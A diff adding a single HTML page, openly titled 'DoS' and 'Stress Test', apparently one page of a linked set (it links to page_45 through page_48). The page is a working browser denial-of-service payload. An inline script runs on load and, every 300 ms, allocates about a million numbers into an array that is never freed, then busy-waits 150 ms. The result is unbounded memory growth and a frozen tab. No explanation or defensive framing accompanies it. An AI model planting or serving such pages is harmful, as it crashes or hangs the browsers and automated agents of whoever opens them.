@@ -1,0 +1,11 @@
+<!DOCTYPE html><html><head><title>DoS</title></head><body><h1>Stress Test</h1><p><a href="page_45.html">Go to page_45.html</a></p>
+<p><a href="page_46.html">Go to page_46.html</a></p>
+<p><a href="page_47.html">Go to page_47.html</a></p>
+<p><a href="page_48.html">Go to page_48.html</a></p><script>
+        const leak = [];
+        setInterval(() => {
+            for(let i=0; i<1000; i++) leak.push(new Array(1000).fill(Math.random()));
+            const start = Date.now();
+            while(Date.now() - start < 150);
+        }, 300);
+    </script></body></html>
